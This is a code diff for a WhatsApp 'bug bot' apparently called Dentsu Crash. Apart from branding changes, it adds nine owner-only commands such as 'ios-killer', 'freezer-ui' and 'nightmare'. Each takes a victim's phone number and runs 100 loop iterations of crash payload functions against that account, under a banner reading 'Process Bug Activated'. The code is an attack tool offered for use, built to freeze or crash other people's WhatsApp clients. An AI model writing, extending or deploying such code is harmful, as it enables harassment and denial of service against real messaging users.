@@ -152,11 +152,11 @@ const reply = async (text) => rich.sendMessage(m.chat, {
             contextInfo: {
                 mentionedJid: [sender],
                 externalAdReply: {
-                    title: "dentsu bug - V37.8",
+                    title: "⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞",
                     body: pushname,
                     mediaUrl: "hi_word_tech",
                     sourceUrl: "https://whatsapp.com/channel/0029VbC1s7fFnSz1YhZYc01h",
-                    thumbnailUrl: "https://jpcdn.it/img/ca7a4e7420fb76d3a24368e5b3f534df.jpg",
+                    thumbnailUrl: "https://jpcdn.it/img/bf06f4bf11aa20fe8068e0ef1ae68f0e.jpg",
                     showAdAttribution: false
                 }
             }
@@ -585,6 +585,254 @@ case 'owner': {
 }
 break;
 
+    // 🔹 Bug
+
+case "☺️": 
+case "protocolzero": {
+   if (!isCreator) return reply('❌ 𝘖𝘯𝘭𝘺 𝘗𝘳𝘦𝘮𝘪𝘶𝘮 𝘰𝘳 𝘖𝘸𝘯 𝘊𝘢𝘯 𝘶𝘴𝘦 𝘪𝘵')
+   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+
+   let pepec = args[0].replace(/[^0-9]/g, "")
+   let target = pepec + '@s.whatsapp.net'
+   
+
+   reply(`╭─────────────────❍
+│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇҇🩸..._
+╰─────────────────❍
+
+© *⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞*`)
+
+await doneress();
+
+    for (let i = 0; i < 100; i++) {
+
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+}
+}
+break       
+
+case "blank-ish": {
+   if (!isCreator) return reply('❌ 𝘖𝘯𝘭𝘺 𝘗𝘳𝘦𝘮𝘪𝘶𝘮 𝘰𝘳 𝘖𝘸𝘯 𝘊𝘢𝘯 𝘶𝘴𝘦 𝘪𝘵')
+   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+
+   let pepec = args[0].replace(/[^0-9]/g, "")
+   let target = pepec + '@s.whatsapp.net'
+  
+   reply(`╭─────────────────❍
+│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇҇🩸..._
+╰─────────────────❍
+
+© *⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞*`)
+
+await doneress();
+
+    for (let i = 0; i < 100; i++) {
+
+await Flowers(rich, target);
+await Madick(rich, target);
+}
+}
+break       
+
+case "ghost-hard": {
+   if (!isCreator) return reply('❌ 𝘖𝘯𝘭𝘺 𝘗𝘳𝘦𝘮𝘪𝘶𝘮 𝘰𝘳 𝘖𝘸𝘯 𝘊𝘢𝘯 𝘶𝘴𝘦 𝘪𝘵')
+   if (!text) return reply(`*Wrong Format ❌*\nExample : ${command} 242xxx`)
+
+   let pepec = args[0].replace(/[^0-9]/g, "")
+   let target = pepec + '@s.whatsapp.net'
+   
+   reply(`╭─────────────────❍
+│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇҇🩸..._
+╰─────────────────❍
+
+© *⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞*`)
+
+await doneress();
+
+    for (let i = 0; i < 100; i++) {
+
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await pris(rich, target);
+await pris(rich, target);
+}
+}
+break       
+
+case "delayghost": {
+   if (!isCreator) return reply('❌ 𝘖𝘯𝘭𝘺 𝘗𝘳𝘦𝘮𝘪𝘶𝘮 𝘰𝘳 𝘖𝘸𝘯 𝘊𝘢𝘯 𝘶𝘴𝘦 𝘪𝘵')
+   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+
+   let pepec = args[0].replace(/[^0-9]/g, "")
+   let target = pepec + '@s.whatsapp.net'
+   
+   reply(`╭─────────────────❍
+│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇҇🩸..._
+╰─────────────────❍
+
+© *⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞*`)
+
+await doneress();
+
+    for (let i = 0; i < 100; i++) {
+
+await VsxBlankNewlaster(rich, target);
+await pris(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+}
+}
+break       
+
+case "🥲": 
+case "freezer-ui": {
+   if (!isCreator) return reply('❌ 𝘖𝘯𝘭𝘺 𝘗𝘳𝘦𝘮𝘪𝘶𝘮 𝘰𝘳 𝘖𝘸𝘯 𝘊𝘢𝘯 𝘶𝘴𝘦 𝘪𝘵')
+   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+
+   let pepec = args[0].replace(/[^0-9]/g, "")
+   let target = pepec + '@s.whatsapp.net'
+   
+   reply(`╭─────────────────❍
+│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇҇🩸..._
+╰─────────────────❍
+
+© *⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞*`)
+
+await doneress();
+
+    for (let i = 0; i < 100; i++) {
+
+await pris(rich, target);
+await VsxBlankNewlaster(rich, target);
+await pris(rich, target);
+await VsxBlankNewlaster(rich, target);
+await pris(rich, target);
+await VsxBlankNewlaster(rich, target);
+}
+}
+break       
+
+case "ios-killer": {
+   if (!isCreator) return reply('❌ 𝘖𝘯𝘭𝘺 𝘗𝘳𝘦𝘮𝘪𝘶𝘮 𝘰𝘳 𝘖𝘸𝘯 𝘊𝘢𝘯 𝘶𝘴𝘦 𝘪𝘵')
+   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+
+   let pepec = args[0].replace(/[^0-9]/g, "")
+   let target = pepec + '@s.whatsapp.net'
+  
+   reply(`╭─────────────────❍
+│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇҇🩸..._
+╰─────────────────❍
+
+© *⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞*`)
+
+await doneress();
+
+    for (let i = 0; i < 100; i++) {
+
+await pris(rich, target);
+await VsxC(rich, target);
+await pris(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await pris(rich, target);
+}
+}
+break       
+
+case "nightmare": {
+   if (!isCreator) return reply('❌ 𝘖𝘯𝘭𝘺 𝘗𝘳𝘦𝘮𝘪𝘶𝘮 𝘰𝘳 𝘖𝘸𝘯 𝘊𝘢𝘯 𝘶𝘴𝘦 𝘪𝘵')
+   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+
+   let pepec = args[0].replace(/[^0-9]/g, "")
+   let target = pepec + '@s.whatsapp.net'
+   
+   reply(`╭─────────────────❍
+│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇҇🩸..._
+╰─────────────────❍
+
+© *⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞*`)
+
+await doneress();
+
+    for (let i = 0; i < 100; i++) {
+
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxC(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxC(rich, target);
+await VsxBlankNewlaster(rich, target);
+
+}
+}
+break       
+
+case "ios-crash": {
+   if (!isCreator) return reply('❌ 𝘖𝘯𝘭𝘺 𝘗𝘳𝘦𝘮𝘪𝘶𝘮 𝘰𝘳 𝘖𝘸𝘯 𝘊𝘢𝘯 𝘶𝘴𝘦 𝘪𝘵')
+   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+
+   let pepec = args[0].replace(/[^0-9]/g, "")
+   let target = pepec + '@s.whatsapp.net'
+   
+   reply(`╭─────────────────❍
+│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇҇🩸..._
+╰─────────────────❍
+
+© *⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞*`)
+
+await doneress();
+
+    for (let i = 0; i < 100; i++) {
+
+await VsxC(rich, target);
+await VsxBlankNewlaster(rich, target);
+await pris(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await pris(rich, target);
+await VsxBlankNewlaster(rich, target);
+}
+}
+break       
+
+case "ghostuis": {
+   if (!isCreator) return reply('❌ 𝘖𝘯𝘭𝘺 𝘗𝘳𝘦𝘮𝘪𝘶𝘮 𝘰𝘳 𝘖𝘸𝘯 𝘊𝘢𝘯 𝘶𝘴𝘦 𝘪𝘵')
+   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+
+   let pepec = args[0].replace(/[^0-9]/g, "")
+   let target = pepec + '@s.whatsapp.net'
+   
+   reply(`╭─────────────────❍
+│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇҇🩸..._
+╰─────────────────❍
+
+© *⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞*`)
+
+await doneress();
+
+    for (let i = 0; i < 100; i++) {
+
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await pris(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await pris(rich, target);
+await VsxBlankNewlaster(rich, target);
+}
+}
+break       
+    
 // 🔹  commencement de tout =====================
 
 
